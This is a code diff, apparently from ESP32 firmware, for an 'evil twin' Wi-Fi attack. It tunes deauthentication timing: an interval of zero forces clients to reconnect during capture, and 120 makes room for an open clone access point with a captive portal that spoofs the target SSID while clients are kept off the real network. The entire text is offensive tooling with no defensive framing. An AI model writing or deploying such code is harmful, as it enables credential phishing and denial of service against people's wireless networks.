@@ -155,6 +155,7 @@ static void startCapture() {
   });
   esp_wifi_set_promiscuous(true);
   esp_wifi_set_channel(s_ch, WIFI_SECOND_CHAN_NONE);
+  deauthSetInterval(0);                        // aggressive: no clone yet, force reconnects
   deauthStart(s_bssid, s_ch, "", 0);          // broadcast, no time limit
   s_capUntil = millis() + ET_CAPTURE_TIMEOUT_MS;
 }
@@ -163,6 +164,7 @@ static void enterTwin() {
   esp_wifi_set_promiscuous(false);
   portalStart(s_ssid, "wifi");                // open clone AP + captive portal
   esp_wifi_set_channel(s_ch, WIFI_SECOND_CHAN_NONE);  // force clone onto target ch
+  deauthSetInterval(120);                      // gentle: leave airtime for the clone
   deauthStart(s_bssid, s_ch, "", 0);          // keep clients off the real AP
   s_phase = ET_TWIN;
 }
